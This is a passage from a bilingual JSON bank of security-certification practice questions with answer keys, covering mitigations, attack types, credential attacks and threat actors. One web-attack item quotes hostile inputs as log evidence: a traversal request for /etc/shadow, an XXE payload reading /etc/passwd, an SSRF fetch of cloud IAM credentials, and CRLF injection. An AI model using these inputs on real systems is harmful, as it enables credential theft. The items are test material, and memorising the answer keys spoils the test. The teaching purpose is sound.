+        "prompt": "A security architect is mapping enterprise mitigation techniques to their definitions. Complete each statement by placing the correct term in the blank. Click a word chip, then click the blank to assign it. Each word is used once; two extra words are distractors.\n\n1. Dividing a network into isolated zones so a compromise in one zone cannot spread freely is called ____.\n\n2. Granting each user and service only the permissions required for their role applies the principle of ____.\n\n3. Applying vendor security updates to close known vulnerabilities is called ____.\n\n4. Continuously reviewing logs, alerts, and traffic for signs of malicious activity is ____.\n\n5. Sanitizing storage media and revoking certificates before retiring hardware is part of ____.\n\n6. Disabling unnecessary ports and services and removing unneeded software strengthens systems through ____.",
+        "context": "Click a word chip, then click the blank to assign it. Each word is used once; extra words are distractors.",
+        "hint": "Match each statement to the single enterprise practice it describes. The available words include several related security concepts, so read each statement's defining action carefully before assigning.",
+        "explanation": "Segmentation divides networks into zones that contain a compromise. Least privilege grants only the permissions a role requires. Patching applies vendor updates to close vulnerabilities. Monitoring reviews logs, alerts, and traffic for malicious activity. Decommissioning safely retires assets through sanitization and certificate revocation. Hardening removes unnecessary software and disables unneeded ports, services, and protocols. Encryption and isolation are related controls but do not match these statements."
+      },
+      "es": {
+        "title": "Banco de palabras (2.5)",
+        "prompt": "Un arquitecto de seguridad está mapeando técnicas empresariales de mitigación con sus definiciones. Completa cada enunciado colocando el término correcto en el espacio en blanco. Haz clic en una ficha de palabra y luego en el espacio en blanco para asignarla. Cada palabra se usa una vez; dos palabras adicionales son distractores.\n\n1. Dividir una red en zonas aisladas para que un compromiso en una zona no pueda propagarse libremente se denomina ____.\n\n2. Otorgar a cada usuario y servicio únicamente los permisos requeridos para su función aplica el principio de ____.\n\n3. Aplicar actualizaciones de seguridad del proveedor para cerrar vulnerabilidades conocidas se denomina ____.\n\n4. Revisar continuamente registros, alertas y tráfico en busca de señales de actividad maliciosa es ____.\n\n5. Sanitizar medios de almacenamiento y revocar certificados antes de retirar hardware forma parte de ____.\n\n6. Deshabilitar puertos y servicios innecesarios y eliminar software superfluo fortalece los sistemas mediante ____.",
+        "context": "Haz clic en una ficha de palabra y luego en el espacio en blanco para asignarla. Cada palabra se usa una vez; las palabras sobrantes son distractores.",
+        "hint": "Relaciona cada enunciado con la única práctica empresarial que describe. Las palabras disponibles incluyen varios conceptos de seguridad relacionados, así que lee con atención la acción definitoria de cada enunciado antes de asignarla.",
+        "explanation": "Segmentation (segmentación) divide las redes en zonas que contienen un compromiso. Least privilege (mínimo privilegio) otorga solo los permisos que requiere un rol. Patching (parcheo) aplica actualizaciones del proveedor para cerrar vulnerabilidades. Monitoring (monitorización) revisa registros, alertas y tráfico en busca de actividad maliciosa. Decommissioning (retirada/desmantelamiento) retira activos de forma segura mediante sanitización y revocación de certificados. Hardening (endurecimiento) elimina software innecesario y deshabilita puertos, servicios y protocolos prescindibles. Encryption (cifrado) e Isolation (aislamiento) son controles relacionados, pero no coinciden con estos enunciados."
+      },
+      "tipo": "word-bank",
+      "bank": [
+        {
+          "id": "w1",
+          "text": "Segmentation"
+        },
+        {
+          "id": "w2",
+          "text": "Least privilege"
+        },
+        {
+          "id": "w3",
+          "text": "Patching"
+        },
+        {
+          "id": "w4",
+          "text": "Monitoring"
+        },
+        {
+          "id": "w5",
+          "text": "Decommissioning"
+        },
+        {
+          "id": "w6",
+          "text": "Hardening"
+        },
+        {
+          "id": "w7",
+          "text": "Encryption"
+        },
+        {
+          "id": "w8",
+          "text": "Isolation"
+        }
+      ],
+      "blanks": [
+        {
+          "id": "b1",
+          "label": "1. Network division into isolated zones",
+          "correctOptionId": "w1"
+        },
+        {
+          "id": "b2",
+          "label": "2. Minimum permissions per role",
+          "correctOptionId": "w2"
+        },
+        {
+          "id": "b3",
+          "label": "3. Applying vendor updates",
+          "correctOptionId": "w3"
+        },
+        {
+          "id": "b4",
+          "label": "4. Reviewing logs and alerts",
+          "correctOptionId": "w4"
+        },
+        {
+          "id": "b5",
+          "label": "5. Retiring hardware safely",
+          "correctOptionId": "w5"
+        },
+        {
+          "id": "b6",
+          "label": "6. Removing unnecessary software",
+          "correctOptionId": "w6"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-022",
+      "sourceId": "ib-pbq6",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "matching",
+      "origen": "interactive-bank",
+      "origenLabel": "Banco interactivo",
+      "en": {
+        "title": "Sequencing",
+        "prompt": "Order the stages of the Cyber Kill Chain. Assign a position (1–7) to each stage.",
+        "context": "",
+        "hint": "",
+        "explanation": "Recon → Weaponization → Delivery → Exploitation → Installation → C2 → Actions on Objectives."
+      },
+      "es": {
+        "title": "Secuenciación",
+        "prompt": "Ordena las etapas de la Cyber Kill Chain. Asigna una posición (1–7) a cada etapa.",
+        "context": "",
+        "hint": "",
+        "explanation": "Recon (Reconocimiento) → Weaponization (Armamentización) → Delivery (Entrega) → Exploitation (Explotación) → Installation (Instalación) → C2 (Comando y control) → Actions on Objectives (Acciones sobre objetivos)."
+      },
+      "options": [
+        {
+          "id": "o1",
+          "text": "1"
+        },
+        {
+          "id": "o2",
+          "text": "2"
+        },
+        {
+          "id": "o3",
+          "text": "3"
+        },
+        {
+          "id": "o4",
+          "text": "4"
+        },
+        {
+          "id": "o5",
+          "text": "5"
+        },
+        {
+          "id": "o6",
+          "text": "6"
+        },
+        {
+          "id": "o7",
+          "text": "7"
+        }
+      ],
+      "rows": [
+        {
+          "id": "r1",
+          "label": "Reconnaissance",
+          "correctOptionId": "o1"
+        },
+        {
+          "id": "r2",
+          "label": "Weaponization",
+          "correctOptionId": "o2"
+        },
+        {
+          "id": "r3",
+          "label": "Delivery",
+          "correctOptionId": "o3"
+        },
+        {
+          "id": "r4",
+          "label": "Exploitation",
+          "correctOptionId": "o4"
+        },
+        {
+          "id": "r5",
+          "label": "Installation",
+          "correctOptionId": "o5"
+        },
+        {
+          "id": "r6",
+          "label": "Command & Control",
+          "correctOptionId": "o6"
+        },
+        {
+          "id": "r7",
+          "label": "Actions on Objectives",
+          "correctOptionId": "o7"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-023",
+      "sourceId": "ib-pbq7",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "matching",
+      "origen": "interactive-bank",
+      "origenLabel": "Banco interactivo",
+      "en": {
+        "title": "Attack matching",
+        "prompt": "A SOC analyst is triaging alerts. Match each attack to its description.",
+        "context": "",
+        "hint": "",
+        "explanation": "Phishing = email lure · SQLi = database injection · XSS = script in browser · DDoS = traffic flood · On-path = traffic interception."
+      },
+      "es": {
+        "title": "Emparejamiento de ataques",
+        "prompt": "Un analista del SOC está realizando el triaje de alertas. Relaciona cada ataque con su descripción.",
+        "context": "",
+        "hint": "",
+        "explanation": "Phishing = señuelo por correo · SQLi = inyección en base de datos · XSS = script en el navegador · DDoS = inundación de tráfico · On-path = intercepción de tráfico."
+      },
+      "options": [
+        {
+          "id": "o1",
+          "text": "Fraudulent email to steal credentials"
+        },
+        {
+          "id": "o2",
+          "text": "Malicious SQL sent through input fields"
+        },
+        {
+          "id": "o3",
+          "text": "Malicious script runs in a victim browser"
+        },
+        {
+          "id": "o4",
+          "text": "Flood a service with traffic to exhaust it"
+        },
+        {
+          "id": "o5",
+          "text": "Secretly intercept traffic between two parties"
+        }
+      ],
+      "rows": [
+        {
+          "id": "r1",
+          "label": "Phishing",
+          "correctOptionId": "o1"
+        },
+        {
+          "id": "r2",
+          "label": "SQL injection",
+          "correctOptionId": "o2"
+        },
+        {
+          "id": "r3",
+          "label": "Cross-site scripting",
+          "correctOptionId": "o3"
+        },
+        {
+          "id": "r4",
+          "label": "DDoS",
+          "correctOptionId": "o4"
+        },
+        {
+          "id": "r5",
+          "label": "On-path (MITM)",
+          "correctOptionId": "o5"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-024",
+      "sourceId": "ib-pbq8",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "matching",
+      "origen": "interactive-bank",
+      "origenLabel": "Banco interactivo",
+      "en": {
+        "title": "Malware matching",
+        "prompt": "Match each malware type to its defining behavior.",
+        "context": "",
+        "hint": "",
+        "explanation": "Worm self-spreads · Trojan masquerades · Ransomware encrypts for payment · Rootkit hides at kernel · Keylogger captures keystrokes."
+      },
+      "es": {
+        "title": "Emparejamiento de malware",
+        "prompt": "Relaciona cada tipo de malware con su comportamiento definitorio.",
+        "context": "",
+        "hint": "",
+        "explanation": "Worm se autopropaga · Trojan se disfraza · Ransomware cifra para exigir pago · Rootkit se oculta a nivel de kernel · Keylogger captura pulsaciones de teclas."
+      },
+      "options": [
+        {
+          "id": "o1",
+          "text": "Self-replicates across networks with no user action"
+        },
+        {
+          "id": "o2",
+          "text": "Disguised as legitimate software"
+        },
+        {
+          "id": "o3",
+          "text": "Encrypts files and demands payment"
+        },
+        {
+          "id": "o4",
+          "text": "Hides itself with kernel-level privileges"
+        },
+        {
+          "id": "o5",
+          "text": "Records the user keystrokes"
+        }
+      ],
+      "rows": [
+        {
+          "id": "r1",
+          "label": "Worm",
+          "correctOptionId": "o1"
+        },
+        {
+          "id": "r2",
+          "label": "Trojan",
+          "correctOptionId": "o2"
+        },
+        {
+          "id": "r3",
+          "label": "Ransomware",
+          "correctOptionId": "o3"
+        },
+        {
+          "id": "r4",
+          "label": "Rootkit",
+          "correctOptionId": "o4"
+        },
+        {
+          "id": "r5",
+          "label": "Keylogger",
+          "correctOptionId": "o5"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-025",
+      "sourceId": "ib-pbq16",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "matching",
+      "origen": "interactive-bank",
+      "origenLabel": "Banco interactivo",
+      "en": {
+        "title": "Social engineering",
+        "prompt": "Classify each scenario by the social-engineering technique used.",
+        "context": "",
+        "hint": "",
+        "explanation": "Email = phishing · voice = vishing · SMS = smishing · physical follow = tailgating · executive target = whaling."
+      },
+      "es": {
+        "title": "Ingeniería social",
+        "prompt": "Clasifica cada escenario según la técnica de ingeniería social utilizada.",
+        "context": "",
+        "hint": "",
+        "explanation": "Correo electrónico = Phishing · voz = Vishing · SMS = Smishing · seguimiento físico = Tailgating · objetivo ejecutivo = Whaling."
+      },
+      "options": [
+        {
+          "id": "o1",
+          "text": "Phishing"
+        },
+        {
+          "id": "o2",
+          "text": "Vishing"
+        },
+        {
+          "id": "o3",
+          "text": "Smishing"
+        },
+        {
+          "id": "o4",
+          "text": "Tailgating"
+        },
+        {
+          "id": "o5",
+          "text": "Whaling"
+        }
+      ],
+      "rows": [
+        {
+          "id": "r1",
+          "label": "Deceptive email with a malicious link",
+          "correctOptionId": "o1"
+        },
+        {
+          "id": "r2",
+          "label": "Scam phone call",
+          "correctOptionId": "o2"
+        },
+        {
+          "id": "r3",
+          "label": "Malicious SMS text message",
+          "correctOptionId": "o3"
+        },
+        {
+          "id": "r4",
+          "label": "Following staff through a secure door",
+          "correctOptionId": "o4"
+        },
+        {
+          "id": "r5",
+          "label": "Spear phishing aimed at the CEO",
+          "correctOptionId": "o5"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-026",
+      "sourceId": "ib-pbq21",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "matching",
+      "origen": "interactive-bank",
+      "origenLabel": "Banco interactivo",
+      "en": {
+        "title": "Credential attack matching",
+        "prompt": "A SOC analyst reviews the past week's authentication alerts. Each entry below comes from SIEM alerts, DC security event logs, or the VPN gateway. Match each observed behavior to the credential attack technique it represents. (One option is a distractor — it matches no observation.)",
+        "context": "",
+        "hint": "",
+        "explanation": "Password spraying: a small set of common passwords tried across many accounts — 2 attempts per account deliberately stays under the typical 3-strike lockout. | Pass-the-hash: successful NTLM network logon (Logon Type 3) from an unexpected workstation with no matching interactive logon — the attacker captured the NTLM hash via Mimikatz and used it directly; plaintext password is never needed. | Credential stuffing: uses exact username+password PAIRS from a prior breach, not a chosen password list — the match to a known breach DB and distributed-IP pattern (botnet) are the giveaways. | Kerberoasting: mass TGS requests (Event 4769) from a low-privilege user for SPN-registered service accounts in seconds, always requesting RC4 (0x17) — offline cracking happens locally, no lockout is triggered. | Replay attack: a valid session token is reused after the session closed and the device is offline — differs from pass-the-hash in that it targets a session/bearer token, not an NTLM hash. | Brute force: single target account, single source IP, sequential character-set exhaustion, no lockout-evasion strategy. | Distractor — Credential harvesting: the act of collecting credentials (e.g., via phishing or keyloggers) — a precursor activity, not the attack technique shown in any alert above."
+      },
+      "es": {
+        "title": "Emparejamiento de ataques a credenciales",
+        "prompt": "Un analista del SOC revisa las alertas de autenticación de la última semana. Cada entrada siguiente proviene de alertas del SIEM, registros de eventos de seguridad del DC o de la pasarela VPN. Relaciona cada comportamiento observado con la técnica de ataque a credenciales que representa. (Una opción es un distractor: no coincide con ninguna observación.)",
+        "context": "",
+        "hint": "",
+        "explanation": "Password spraying: un pequeño conjunto de contraseñas comunes probadas en muchas cuentas — 2 intentos por cuenta se mantienen deliberadamente por debajo del bloqueo típico de 3 fallos. | Pass-the-Hash: inicio de sesión de red NTLM exitoso (Logon Type 3) desde una estación de trabajo inesperada sin un inicio de sesión interactivo coincidente — el atacante capturó el hash NTLM mediante Mimikatz y lo usó directamente; nunca se necesita la contraseña en texto plano. | Credential stuffing: usa PARES exactos de usuario+contraseña de una brecha previa, no una lista elegida de contraseñas — la coincidencia con una base de datos de brechas conocida y el patrón de IP distribuidas (botnet) son las señales clave. | Kerberoasting: solicitudes masivas de TGS (Event 4769) desde un usuario de bajos privilegios para cuentas de servicio registradas con SPN en segundos, solicitando siempre RC4 (0x17) — el descifrado offline ocurre localmente y no provoca bloqueo. | Replay attack: se reutiliza un token de sesión válido después de cerrar la sesión y con el dispositivo desconectado — difiere de Pass-the-Hash en que apunta a un token de sesión/portador, no a un hash NTLM. | Brute force: una única cuenta objetivo, una única IP de origen, agotamiento secuencial de conjuntos de caracteres y sin estrategia para evadir bloqueos. | Distractor — Credential harvesting: el acto de recopilar credenciales (p. ej., mediante Phishing o keyloggers) — una actividad precursora, no la técnica de ataque mostrada en ninguna de las alertas anteriores."
+      },
+      "options": [
+        {
+          "id": "o1",
+          "text": "Password spraying"
+        },
+        {
+          "id": "o2",
+          "text": "Pass-the-hash"
+        },
+        {
+          "id": "o3",
+          "text": "Credential stuffing"
+        },
+        {
+          "id": "o4",
+          "text": "Kerberoasting"
+        },
+        {
+          "id": "o5",
+          "text": "Replay attack"
+        },
+        {
+          "id": "o6",
+          "text": "Brute force"
+        },
+        {
+          "id": "o7",
+          "text": "Credential harvesting"
+        }
+      ],
+      "rows": [
+        {
+          "id": "r1",
+          "label": "SIEM: 312 AD accounts each received exactly 2 login attempts over 6 hours using \"Summer2024!\" and \"Welcome1\". Zero accounts were locked out.",
+          "correctOptionId": "o1"
+        },
+        {
+          "id": "r2",
+          "label": "DC Log — Event ID 4624 (Logon Type 3 / Network): CORP\\domain.admin authenticated to FILESERVER01 from ws-developer-12 (10.0.4.87). No interactive logon for this account exists on any host this week. The domain admin is on PTO.",
+          "correctOptionId": "o2"
+        },
+        {
+          "id": "r3",
+          "label": "Web portal log: 12,847 failed logins over 3.5 hours from 94 distinct IPs. 341 succeeded. Cross-referencing against HaveIBeenPwned confirms all 341 successful credential pairs appear in a leaked e-commerce breach database.",
+          "correctOptionId": "o3"
+        },
+        {
+          "id": "r4",
+          "label": "DC Log — Event ID 4769 (Kerberos TGS Request): 214 service ticket requests for SPN-registered accounts in 9 minutes from ws-finance-03 (user: jsmith). All tickets use encryption type 0x17 (RC4-HMAC). jsmith has no documented need to access any of these services.",
+          "correctOptionId": "o4"
+        },
+        {
+          "id": "r5",
+          "label": "VPN gateway log: Session token originally issued at 08:52 AM reused for a successful authentication at 11:47 PM — 15 hours after issuance (policy lifetime: 12 hours). The legitimate user's registered device has been offline since 6:00 PM per MDM telemetry.",
+          "correctOptionId": "o5"
+        },
+        {
+          "id": "r6",
+          "label": "IdP alert: svc-backup-prod received 50,000 failed login attempts in 97 minutes from a single source IP. Attempts are sequential, incrementing through the full printable character set. Account is now locked.",
+          "correctOptionId": "o6"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-027",
+      "sourceId": "ib-pbq22",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "matching",
+      "origen": "interactive-bank",
+      "origenLabel": "Banco interactivo",
+      "en": {
+        "title": "Web application attack matching",
+        "prompt": "A security engineer is performing post-incident forensics on a breached web application. Each observation below comes from WAF alerts, application server logs, or user reports. Match each observation to the web attack technique it represents. (One option is a distractor.)",
+        "context": "",
+        "hint": "",
+        "explanation": "Path traversal: ../  sequences walk the filesystem out of the web root to reach system files (/etc/shadow) — fix: canonicalize paths and validate against an allowlist before any filesystem call. | Clickjacking: an invisible iframe overlays the legitimate button so the victim's click hits the attacker's hidden element — fix: X-Frame-Options: DENY or Content-Security-Policy frame-ancestors 'none'. | XXE injection: the XML parser processes a SYSTEM entity directive and embeds a local file's contents into the document — fix: disable DTD/external entity processing in the XML library (FEATURE_SECURE_PROCESSING). | IDOR: the API exposes internal object identifiers (invoice IDs) without verifying the authenticated user owns that object — fix: server-side per-object authorization on every resource access. | SSRF: a user-supplied URL causes the SERVER to issue an outbound request to an internal endpoint unreachable from the internet (169.254.169.254 = AWS metadata service) — fix: allowlist outbound destinations; block requests to link-local and RFC 1918 ranges. | HTTP response splitting: CRLF injection into a response header terminates the first response and begins a second attacker-controlled one with forged cookies — fix: strip CRLF from all values before writing to response headers. | Distractor — CSRF: would forge a cross-site request that carries the victim's session cookie to a legitimate endpoint; the clickjacking observation involves UI redressing (invisible overlay), not a forged background request. Common confusion: SSRF and XXE both cause the server to access internal resources, but SSRF exploits a URL parameter while XXE exploits the XML parser's entity processing."
+      },
+      "es": {
+        "title": "Emparejamiento de ataques a aplicaciones web",
+        "prompt": "Un ingeniero de seguridad está realizando análisis forense posterior a un incidente en una aplicación web vulnerada. Cada observación siguiente proviene de alertas del WAF, registros del servidor de aplicaciones o reportes de usuarios. Relaciona cada observación con la técnica de ataque web que representa. (Una opción es un distractor.)",
+        "context": "",
+        "hint": "",
+        "explanation": "Path traversal: las secuencias ../ salen de la raíz web en el sistema de archivos para alcanzar archivos del sistema (/etc/shadow) — solución: canonicalizar rutas y validarlas contra una lista blanca antes de cualquier llamada al sistema de archivos. | Clickjacking: un iframe invisible se superpone al botón legítimo para que el clic de la víctima pulse el elemento oculto del atacante — solución: X-Frame-Options: DENY o Content-Security-Policy frame-ancestors 'none'. | XXE injection: el analizador XML procesa una directiva de entidad SYSTEM e incrusta el contenido de un archivo local en el documento — solución: deshabilitar el procesamiento de DTD y entidades externas en la librería XML (FEATURE_SECURE_PROCESSING). | IDOR: la API expone identificadores internos de objetos (ID de facturas) sin verificar que el usuario autenticado sea propietario de ese objeto — solución: autorización por objeto en el servidor en cada acceso a recurso. | SSRF: una URL proporcionada por el usuario hace que el SERVIDOR emita una solicitud saliente hacia un endpoint interno inaccesible desde Internet (169.254.169.254 = servicio de metadatos de AWS) — solución: permitir solo destinos salientes en lista blanca; bloquear solicitudes a rangos link-local y RFC 1918. | HTTP response splitting: la inyección CRLF en una cabecera de respuesta finaliza la primera respuesta e inicia una segunda controlada por el atacante con cookies falsificadas — solución: eliminar CRLF de todos los valores antes de escribir en cabeceras de respuesta. | Distractor — CSRF: falsificaría una solicitud entre sitios que lleva la cookie de sesión de la víctima a un endpoint legítimo; la observación de Clickjacking implica superposición de interfaz (capa invisible), no una solicitud falsificada en segundo plano. Confusión frecuente: tanto SSRF como XXE hacen que el servidor acceda a recursos internos, pero SSRF explota un parámetro URL mientras que XXE explota el procesamiento de entidades del analizador XML."
+      },
+      "options": [
+        {
+          "id": "o1",
+          "text": "Path traversal"
+        },
+        {
+          "id": "o2",
+          "text": "Clickjacking"
+        },
+        {
+          "id": "o3",
+          "text": "XXE injection"
+        },
+        {
+          "id": "o4",
+          "text": "IDOR"
+        },
+        {
+          "id": "o5",
+          "text": "SSRF"
+        },
+        {
+          "id": "o6",
+          "text": "HTTP response splitting"
+        },
+        {
+          "id": "o7",
+          "text": "CSRF"
+        }
+      ],
+      "rows": [
+        {
+          "id": "r1",
+          "label": "WAF alert: GET /download?file=../../../etc/shadow returned HTTP 200 with the contents of /etc/shadow. The file parameter was passed directly to a filesystem read function without canonicalization.",
+          "correctOptionId": "o1"
+        },
+        {
+          "id": "r2",
+          "label": "User report: \"I clicked the Confirm Transfer button on my bank's payment page and an unexpected transfer to an unknown account processed simultaneously. The page looked completely normal — the button appeared to be in the correct position.\"",
+          "correctOptionId": "o2"
+        },
+        {
+          "id": "r3",
+          "label": "WAF alert: POST body contains <!DOCTYPE t [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>. The application's XML parser evaluated the entity and the response included the contents of /etc/passwd.",
+          "correctOptionId": "o3"
+        },
+        {
+          "id": "r4",
+          "label": "API log: Authenticated user (account_id: 2847) issued GET /api/v2/invoices/3001, /3002, /3003 in sequence. All returned HTTP 200 with complete invoice data belonging to other customers. The API validates authentication but applies no per-object authorization check.",
+          "correctOptionId": "o4"
+        },
+        {
+          "id": "r5",
+          "label": "Outbound request log: Application fetched http://169.254.169.254/latest/meta-data/iam/security-credentials/app-role in response to a user-supplied webhook URL. AWS IAM credentials were returned to the end user in the response body.",
+          "correctOptionId": "o5"
+        },
+        {
+          "id": "r6",
+          "label": "Proxy log: A header value contains the URL-encoded sequence %0d%0a (CRLF). The HTTP response contains two complete response blocks — the second one with attacker-controlled headers including a forged Set-Cookie value for an admin session.",
+          "correctOptionId": "o6"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-028",
+      "sourceId": "ib-pbq32",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "matching",
+      "origen": "interactive-bank",
+      "origenLabel": "Banco interactivo",
+      "en": {
+        "title": "Threat actor matching",
+        "prompt": "A threat intelligence analyst is profiling recent incidents. Match each description to the threat actor type.",
+        "context": "",
+        "hint": "",
+        "explanation": "Sort actors by RESOURCES and MOTIVATION. Nation-states have effectively unlimited funding and patience, pursuing espionage and strategic disruption — they are the actor most associated with true zero-days and multi-year dwell time. Organized crime is equally professional but profit-driven, which is why ransomware-as-a-service is a business model. Hacktivists want visibility, so their attacks are loud by design. Unskilled attackers (script kiddies) use others’ tools and are dangerous mainly because those tools are freely available. The insider is distinguished not by motivation but by ALREADY having authorized access, defeating perimeter controls entirely. Shadow IT is the outlier: unmanaged risk created without any malicious intent at all."
+      },
+      "es": {
+        "title": "Emparejamiento de actores de amenazas",
+        "prompt": "Un analista de inteligencia de amenazas está perfilando incidentes recientes. Relaciona cada descripción con el tipo de actor de amenazas.",
+        "context": "",
+        "hint": "",
+        "explanation": "Clasifica a los actores por RECURSOS y MOTIVACIÓN. Los actores estado-nación (Nation-state) cuentan con financiación y paciencia prácticamente ilimitadas, y buscan espionaje y disrupción estratégica — son el actor más asociado con Zero-day reales y tiempos de permanencia de varios años. El crimen organizado es igual de profesional pero orientado al lucro, razón por la cual el Ransomware-as-a-Service es un modelo de negocio. Los hacktivistas buscan visibilidad, por lo que sus ataques son ruidosos por diseño. Los atacantes sin experiencia (script kiddies) usan herramientas de terceros y son peligrosos principalmente porque esas herramientas están disponibles libremente. El insider se distingue no por su motivación, sino por TENER YA acceso autorizado, eludiendo por completo los controles perimetrales. El Shadow IT es la excepción: riesgo no gestionado creado sin ninguna intención maliciosa."
+      },
+      "options": [
+        {
+          "id": "o1",
+          "text": "Nation-state"
+        },
+        {
+          "id": "o2",
+          "text": "Hacktivist"
+        },
+        {
+          "id": "o3",
+          "text": "Organized crime"
+        },
+        {
+          "id": "o4",
+          "text": "Unskilled attacker"
+        },
+        {
+          "id": "o5",
+          "text": "Insider threat"
+        },
+        {
+          "id": "o6",
+          "text": "Shadow IT"
+        }
+      ],
+      "rows": [
+        {
+          "id": "r1",
+          "label": "Extremely well resourced, highly sophisticated, pursuing espionage or disruption aligned to government objectives",
+          "correctOptionId": "o1"
+        },
+        {
+          "id": "r2",
+          "label": "Attacks to advance a political or social cause, favoring publicity such as defacement and data leaks over profit",
+          "correctOptionId": "o2"
+        },
+        {
+          "id": "r3",
+          "label": "Professional criminal enterprise motivated by financial gain, operating ransomware and fraud at scale",
+          "correctOptionId": "o3"
+        },
+        {
+          "id": "r4",
+          "label": "Limited technical skill, relying on tools and exploits written by others, often motivated by notoriety",
+          "correctOptionId": "o4"
+        },
+        {
+          "id": "r5",
+          "label": "Already holds legitimate authorized access, making detection dependent on behavioral analytics rather than perimeter controls",
+          "correctOptionId": "o5"
+        },
+        {
+          "id": "r6",
+          "label": "A department deploying an unsanctioned SaaS application without IT approval, creating unmanaged risk without malicious intent",
+          "correctOptionId": "o6"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-029",
+      "sourceId": "ib-pbq33",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "matching",
+      "origen": "interactive-bank",
+      "origenLabel": "Banco interactivo",
+      "en": {
+        "title": "Vulnerability mitigation",
+        "prompt": "A secure code review produced several findings. Match each vulnerability to the mitigation that MOST directly addresses its root cause.",
+        "context": "",
+        "hint": "",
+        "explanation": "Each mitigation must address the ROOT CAUSE, not merely the symptom. SQL injection is fixed by keeping user input as DATA rather than executable query text — parameterized queries and properly written stored procedures do this; input filtering alone is bypassable. XSS is an OUTPUT problem: encode on the way out, using encoding appropriate to the context (HTML body, attribute, JavaScript, URL). CSRF exploits the browser automatically attaching cookies, so the fix is an unpredictable token the attacker cannot forge plus SameSite to stop cross-site cookie attachment. Buffer overflows need bounds checking in code, with ASLR and DEP as defense in depth that raises exploitation cost. TOCTOU is a timing gap — operate atomically on a handle instead of re-resolving the path. Session fixation is defeated by issuing a NEW session ID at the moment privilege changes."
+      },
+      "es": {
+        "title": "Mitigación de vulnerabilidades",
+        "prompt": "Una revisión de código seguro arrojó varios hallazgos. Relaciona cada vulnerabilidad con la mitigación que aborda más DIRECTAMENTE su causa raíz.",
+        "context": "",
+        "hint": "",
+        "explanation": "Cada mitigación debe abordar la CAUSA RAÍZ, no solo el síntoma. SQLi se corrige manteniendo la entrada del usuario como DATOS en lugar de texto de consulta ejecutable — las consultas parametrizadas y los procedimientos almacenados bien escritos logran esto; el filtrado de entrada por sí solo es eludible. XSS es un problema de SALIDA: codifica al salir utilizando la codificación adecuada al contexto (cuerpo HTML, atributo, JavaScript, URL). CSRF explota que el navegador adjunte cookies automáticamente, por lo que la solución es un token impredecible que el atacante no pueda falsificar junto con SameSite para evitar el envío de cookies entre sitios. Buffer Overflow requiere comprobación de límites en el código, con ASLR y DEP como defensa en profundidad que eleva el coste de explotación. TOCTOU es una brecha temporal (Race Condition) — opera atómicamente sobre un descriptor en lugar de volver a resolver la ruta. La fijación de sesión (session fixation) se derrota emitiendo un NUEVO ID de sesión en el momento en que cambian los privilegios."
+      },
+      "options": [
+        {
+          "id": "o1",
+          "text": "Parameterized queries"
+        },
+        {
+          "id": "o2",
+          "text": "Context-aware output encoding"
+        },
+        {
+          "id": "o3",
+          "text": "Anti-CSRF token + SameSite cookie"
+        },
+        {
+          "id": "o4",
+          "text": "Bounds checking + ASLR/DEP"
+        },
+        {
+          "id": "o5",
+          "text": "Atomic operations on a file handle"
+        },
+        {
+          "id": "o6",
+          "text": "Regenerate session ID after login"
+        },
+        {
+          "id": "o7",
+          "text": "Longer password policy"
+        }
+      ],
+      "rows": [
+        {
+          "id": "r1",
+          "label": "SQL injection in a reporting query built by string concatenation",
+          "correctOptionId": "o1"
+        },
+        {
+          "id": "r2",
+          "label": "Reflected cross-site scripting in a search results page",
+          "correctOptionId": "o2"
+        },
+        {
+          "id": "r3",
+          "label": "Cross-site request forgery on the funds-transfer endpoint",
+          "correctOptionId": "o3"
+        },
+        {
+          "id": "r4",
+          "label": "Buffer overflow in a C string-handling routine",
+          "correctOptionId": "o4"
+        },
+        {
+          "id": "r5",
+          "label": "Time-of-check to time-of-use race condition on a file path",
+          "correctOptionId": "o5"
+        },
+        {
+          "id": "r6",
+          "label": "Session fixation allowing an attacker-supplied session ID to become authenticated",
+          "correctOptionId": "o6"
+        }
+      ]
+    },
+    {
+      "id": "pbq-d2-030",
+      "sourceId": "ib-pbq34",
+      "dominio": "dominio-2",
+      "objetivo": "",
+      "tipo": "matching",
+      "origen": "interactive-bank",
+      "origenLabel": "Banco interactivo",
+      "en": {
+        "title": "Wireless & mobile attacks",
+        "prompt": "A security team is investigating incidents affecting mobile and wireless users. Match each description to the attack.",
+        "context": "",
+        "hint": "",
+        "explanation": "The two Bluetooth attacks are a classic exam pair: bluejacking SENDS unwanted data (nuisance), bluesnarfing TAKES data (breach) — remember snarf = steal. Evil twin and deauthentication are usually chained: the attacker deauthenticates clients from the legitimate AP, and they reassociate to the attacker’s identically named twin. 802.11w Protected Management Frames is the direct mitigation, because unprotected management frames carry no authentication. Jamming is a pure availability attack, defeated by spectrum monitoring and locating the transmitter rather than by any cryptographic control. RFID cloning exploits passive tags that respond to any reader, which is why shielded sleeves and cryptographic badge formats exist."
+      },
+      "es": {
+        "title": "Ataques inalámbricos y móviles",
+        "prompt": "Un equipo de seguridad está investigando incidentes que afectan a usuarios móviles e inalámbricos. Relaciona cada descripción con el ataque.",
+        "context": "",
+        "hint": "",
